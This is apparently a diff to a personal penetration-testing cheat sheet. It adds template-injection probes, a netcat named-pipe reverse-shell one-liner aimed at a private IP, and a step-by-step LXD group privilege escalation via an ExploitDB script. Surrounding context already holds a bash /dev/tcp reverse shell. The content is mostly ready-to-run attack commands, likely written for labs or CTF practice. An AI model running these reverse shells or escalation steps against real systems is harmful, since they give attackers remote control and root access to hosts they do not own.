@@ -83,6 +83,20 @@ Usage:
 5. Don't forget Character Encoding, I usually do "Encode all Characters"
 6. ATTACK
 
+## Detection of SSTI Injection
+More payloads can be found at PayloadsAllTheThings
+
+```
+# Smarty
+{'Hello'|upper}
+
+# Jinja2
+{7*7}
+
+# Jade
+{{7*7}}
+```
+
 # Weaponization
 ## Web-Shells
 When Execution of payload is possible inside the WebApp, a Web-Shell might be the next step.  
@@ -101,6 +115,9 @@ echo "import os;os.system(\"bash -c 'bash -i >& /dev/tcp/10.9.2.12/4444 0>&1'\")
 
 # Upgrade a reverse Shell
 python -c 'import pty; pty.spawn("/bin/bash")'
+
+# Payload for Python Code injection Shell
+lol;rm /tmp/f;mkfifo /tmp/f;cat /tmp/f|/bin/sh -i 2>&1|nc 10.8.23.241 9001 >/tmp/f
 
 ```
 
@@ -180,6 +197,30 @@ getcap -r / 2>/dev/null
 find / -writable 2>/dev/null | cut -d "/" -f 2,3 | grep -v proc | sort -u
 ```
 
+#### LXD Group Membership
+When a user is part of the LXD Group it can potentially be exploited to gain root permissions.  
+For that, the following Scrip on [ExploitDB](https://www.exploit-db.com/exploits/46978) can be used.  
+To do so there are a few steps that need to be done to prepare the exploitation:
+```bash
+# Step 1: Download build-alpine (on attacker machine)
+wget https://raw.githubusercontent.com/saghul/lxd-alpine-builder/master/build-alpine 
+
+# Step 2: Build alpine (as root user on attacker machine)
+bash build-alpine 
+
+# Step 3: Run Exploit Script from ExploitDB (on victim machine)
+# Note: The Exploit Script was originally created on Windows. When downloading and directly executing there might be issues on Linux systems.
+# To avoid that, run previously
+dos2unix 46978.sh
+# This will convert it to a unix-based file
+# (an already converted version is located [here](./Payloads/unix_converted_46978.sh) )
+# After that, continnue exploitation
+./Exploit.sh -f <alpine-image-file>
+
+# Step 4: You will have access to the filesystem of the host machine located in /mnt/root
+ls -l /mnt/root
+
+```
 
 ### Windows
 #### Locations of stored Passwords
